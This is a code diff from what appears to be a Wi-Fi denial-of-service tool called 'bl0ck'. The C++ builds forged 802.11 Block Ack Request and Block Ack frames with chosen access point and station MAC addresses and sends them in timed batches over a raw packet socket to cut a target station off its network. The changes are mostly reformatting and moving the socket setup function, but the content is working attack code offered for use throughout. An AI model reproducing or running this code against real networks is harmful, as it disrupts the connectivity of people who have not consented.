@@ -39,7 +39,6 @@ using namespace std;
 using namespace filesystem;
 using namespace chrono;
 using json = nlohmann::json;
-
 static frame_raw_t make_bar_or_ba_frame(
 	const uint8_t subtype, const MacAddr &ap_mac, const MacAddr &sta_mac,
 	const uint16_t fn, const uint16_t sn) {
@@ -56,7 +55,6 @@ static frame_raw_t make_bar_or_ba_frame(
 	raw.push_back(static_cast<uint8_t>(ssc)); raw.push_back(static_cast<uint8_t>(ssc >> 8));
 	return raw;
 }
-
 frame_raw_t get_BAR_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint8_t fn, const uint16_t sn) {
 	static constexpr array<uint8_t, 32> payload = {
 		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
@@ -68,7 +66,6 @@ frame_raw_t get_BAR_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const u
 	raw.insert(raw.end(), payload.begin(), payload.end());
 	return raw;
 }
-
 frame_raw_t get_BA_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const uint16_t fn, const uint16_t sn) {
 	static constexpr array<uint8_t, 24> padding = {
 		0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff, 0xff,
@@ -80,7 +77,6 @@ frame_raw_t get_BA_frame(const MacAddr &ap_mac, const MacAddr &sta_mac, const ui
 	raw.insert(raw.end(), padding.begin(), padding.end());
 	return raw;
 }
-
 static constexpr uint16_t BAR_SN_ADVANCE = 16;
 struct BARSContext {
 	atomic<uint16_t> current_sn{ 0 };
@@ -111,23 +107,6 @@ static void bars_sniffer_thread(
 		iface,
 		filter);
 }
-// Raw AF_PACKET socket with MSG_DONTWAIT: when the USB TX URB queue is full,
-// sendto() returns EAGAIN immediately instead of blocking iface what use synchronous (mt76x2u)
-// Frames are dropped but the timing loop runs as designed
-RawSocket get_unblocking_socket(const string &iface) {
-	const int fd = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL));
-	if(fd < 0) throw runtime_error(string("bl0ck: socket: ") + strerror(errno));
-	ifreq ifr{};
-	strncpy(ifr.ifr_name, iface.c_str(), IFNAMSIZ - 1);
-	if(ioctl(fd, SIOCGIFINDEX, &ifr) < 0) throw runtime_error(string("bl0ck: ioctl: ") + strerror(errno));
-	sockaddr_ll addr{};
-	addr.sll_family = AF_PACKET;
-	addr.sll_protocol = htons(ETH_P_ALL);
-	addr.sll_ifindex = ifr.ifr_ifindex;
-	if(bind(fd, reinterpret_cast<sockaddr *>(&addr), sizeof(addr)) < 0)
-		throw runtime_error(string("bl0ck: bind: ") + strerror(errno));
-	return { fd, addr };
-}
 void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, const int frame_in_batch,
 	const string &attack_type, const int duration_sec, const bool is_random, const int ms_interval) {
 	assert(attack_type == "BAR" || attack_type == "BA" || attack_type == "BARS");
@@ -153,14 +132,33 @@ void block(const MacAddr &sta_mac, const MacAddr &ap_mac, const string &iface, c
 			frame = get_BAR_frame(ap_mac, sta_hw, bars_ctx.current_fn.load(), bars_ctx.current_sn.load());
 		}
 		log(LogLevel::DEBUG, "Sending batch {}", iteration);
-		for(int i = 0; i < frame_in_batch; ++i)
+		for(int i = 0; i < frame_in_batch; ++i) {
 			sendto(
 				fd, frame.data(), frame.size(), MSG_DONTWAIT, reinterpret_cast<const sockaddr *>(&addr), sizeof(addr));
+		}
 		interruptible_sleep(milliseconds(ms_interval));
 		iteration++;
 	}
 	close(fd);
 	log(LogLevel::INFO, "Block attack completed after {} iterations", iteration);
+}
+// Raw AF_PACKET socket with MSG_DONTWAIT: when the USB TX URB queue is full,
+// sendto() returns EAGAIN immediately instead of blocking iface what use synchronous (mt76x2u)
+// Frames are dropped but the timing loop runs as designed
+RawSocket get_unblocking_socket(const string &iface) {
+	const int fd = socket(AF_PACKET, SOCK_RAW, htons(ETH_P_ALL));
+	if(fd < 0) { throw runtime_error(string("bl0ck: socket: ") + strerror(errno)); }
+	ifreq ifr{};
+	strncpy(ifr.ifr_name, iface.c_str(), IFNAMSIZ - 1);
+	if(ioctl(fd, SIOCGIFINDEX, &ifr) < 0) { throw runtime_error(string("bl0ck: ioctl: ") + strerror(errno)); }
+	sockaddr_ll addr{};
+	addr.sll_family = AF_PACKET;
+	addr.sll_protocol = htons(ETH_P_ALL);
+	addr.sll_ifindex = ifr.ifr_ifindex;
+	if(bind(fd, reinterpret_cast<sockaddr *>(&addr), sizeof(addr)) < 0) {
+		throw runtime_error(string("bl0ck: bind: ") + strerror(errno));
+	}
+	return { fd, addr };
 }
 static Bl0ckResult compute_result(const RunStatus &rs) {
 	Bl0ckResult r{};
